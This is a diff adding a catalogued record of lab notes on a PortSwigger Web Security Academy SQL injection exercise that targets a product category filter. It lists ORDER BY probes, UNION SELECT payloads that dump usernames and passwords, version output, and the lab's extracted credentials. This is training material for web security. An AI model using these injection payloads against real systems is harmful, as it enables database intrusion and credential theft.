@@ -1,0 +1,18 @@
+id: wsa/sql-injection/lab-06/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Sql Injection
+tags:
+- wsa
+- sql-injection
+source_repo: Web-Security-Academy-Series
+source_path: sql-injection/lab-06/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/sql-injection/lab-06/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: cbaf0a39bace868083c9e4be4f6a1cf8b124f66a55e72afb8265dad7ac1cd824
+ingest_hash: e250529b32b591dee6e38d177549bd035e1e6105c6db41c570a2552eb3312701
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "SQL Injection - Product category filter\n\nEnd Goal: retrieve all usernames and passwords and login as the administrator user.\n\nAnalysis:\n--------\n\n(1) Find the number of columns that the vulnerable is using:\n' order by 1-- -> not displayed on the page\n' order by 2-- -> displayed on the page\n' order by 3-- -> internal server error\n\n3 - 1 = 2\n\n(2) Find which columns contain text\n' UNION SELECT 'a', NULL--\n' UNION SELECT NULL, 'a'-- ->**\n\n(3) Output data from other tables\n\n' UNION select NULL, username from users--\n' UNION select NULL, password from users--\n\n' UNION select NULL, version()--\n-> PostgreSQL 11.11 (Debian 11.11-1.pgdg90+1) on x86_64-pc-linux-gnu, compiled by gcc (Debian 6.3.0-18+deb9u1) 6.3.0 20170516, 64-bit\n\n' UNION select NULL, username || '*' || password from users--\n\ncarlos*hx8lpsrznosr462ydnvh\nadministrator*35v95vbpktdv4c2nqgak\nwiener*0qc4vtnx4o08sr5nsstf\n\nscript.py <url> "
